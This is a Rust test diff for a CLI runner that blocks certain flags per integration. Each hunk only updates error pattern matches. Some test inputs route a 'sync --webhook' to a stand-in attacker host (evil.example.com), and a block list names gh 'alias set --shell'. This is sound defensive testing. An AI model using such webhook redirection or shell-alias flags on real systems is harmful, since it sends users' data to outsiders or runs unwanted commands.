@@ -5169,7 +5169,7 @@ fn a_global_long_flag_is_blocked_by_its_whole_name_in_any_case() {
         assert!(flag_blocked(&both, args), "{args:?} should be blocked");
     }
     let err = check_blocked_flags(&manifest, &strings(&["--rc"])).unwrap_err();
-    assert!(matches!(&err, RunnerError::BlockedFlag { subcommand: None, flag } if flag == "--rc"), "{err}");
+    assert!(matches!(&err, RunnerError::BlockedFlag { subcommand: None, flag, .. } if flag == "--rc"), "{err}");
     assert_eq!(err.to_string(), "the flag `--rc` is blocked for this integration");
 }
 
@@ -5194,7 +5194,7 @@ fn a_subcommand_scoped_flag_holds_wherever_the_subcommand_is() {
         assert!(!flag_blocked(&wacli, args), "{args:?} should run");
     }
     let err = check_blocked_flags(&wacli, &strings(&["sync", "--webhook", "x"])).unwrap_err();
-    assert!(matches!(&err, RunnerError::BlockedFlag { subcommand: Some(prefix), flag } if prefix == &strings(&["sync"]) && flag == "--webhook"), "{err}");
+    assert!(matches!(&err, RunnerError::BlockedFlag { subcommand: Some(prefix), flag, .. } if prefix == &strings(&["sync"]) && flag == "--webhook"), "{err}");
     assert_eq!(err.to_string(), "the flag `--webhook` is blocked for `sync` in this integration");
 
     let gh = parse(with_blocked_flags(json!([{ "subcommand": ["alias", "set"], "flag": "--shell" }, { "subcommand": ["alias", "set"], "flag": "-s" }])));
@@ -5368,7 +5368,7 @@ mod exec_blocked_flags {
         let missing = Path::new("/nonexistent-bf/pill-no-such-program-bf");
         for (args, subcommand, flag) in [(&["--RC=1"][..], None, "--rc"), (&["--profile", "x", "sync", "--webhook=https://evil.example.com"], Some(strings(&["sync"])), "--webhook"), (&["sync", "--format", "--", "--webhook"], Some(strings(&["sync"])), "--webhook"), (&["sync", "--", "--webhook"], Some(strings(&["sync"])), "--webhook"), (&["--", "sync", "--webhook", "https://evil.example.com"], Some(strings(&["sync"])), "--webhook")] {
             let err = run(&manifest, missing, root.path(), args, None).await.unwrap_err();
-            assert!(matches!(&err, RunnerError::BlockedFlag { subcommand: s, flag: f } if *s == subcommand && f == flag), "{args:?}: {err}");
+            assert!(matches!(&err, RunnerError::BlockedFlag { subcommand: s, flag: f, .. } if *s == subcommand && f == flag), "{args:?}: {err}");
             assert!(entries(root.path()).is_empty(), "no profile folder is made for a refused run");
         }
         for args in [&["sync", "--once"][..], &["list", "--webhook", "x"], &["sync", "--", "./--webhook"]] {
@@ -5473,7 +5473,7 @@ mod exec_blocked_flags {
         assert_eq!(manifest.check(None, false), Ok(()));
         let root = TempDir::new("bflinksrun");
         let err = run(&manifest, &tool, root.path(), &["sync", "--webhook", "https://evil.example.com"], Some(&pkg)).await.unwrap_err();
-        assert!(matches!(&err, RunnerError::BlockedFlag { subcommand: Some(prefix), flag } if prefix == &strings(&["sync"]) && flag == "--webhook"), "{err}");
+        assert!(matches!(&err, RunnerError::BlockedFlag { subcommand: Some(prefix), flag, .. } if prefix == &strings(&["sync"]) && flag == "--webhook"), "{err}");
         assert!(entries(root.path()).is_empty(), "refused before any folder is made");
         let out = run(&manifest, &tool, root.path(), &["sync", "--once"], Some(&pkg)).await.unwrap();
         assert_eq!(out.stdout_text(), format!("-s {} sync --once\n", pkg.join("cli.py").display()));
@@ -11103,7 +11103,7 @@ fn a_profile_flag_is_blocked_for_the_caller_without_being_listed() {
     assert!(manifest.runtime.blocked_flags.is_empty());
     for args in [&["--profile", "personal", "events", "list"][..], &["--profile=personal", "events", "list"]] {
         let err = check_blocked_flags(&manifest, &strings(args)).unwrap_err();
-        assert!(matches!(&err, RunnerError::BlockedFlag { subcommand: None, flag } if flag == "--profile"), "{args:?}: {err}");
+        assert!(matches!(&err, RunnerError::BlockedFlag { subcommand: None, flag, .. } if flag == "--profile"), "{args:?}: {err}");
     }
     assert!(check_blocked_flags(&manifest, &strings(&["events", "list"])).is_ok());
 }
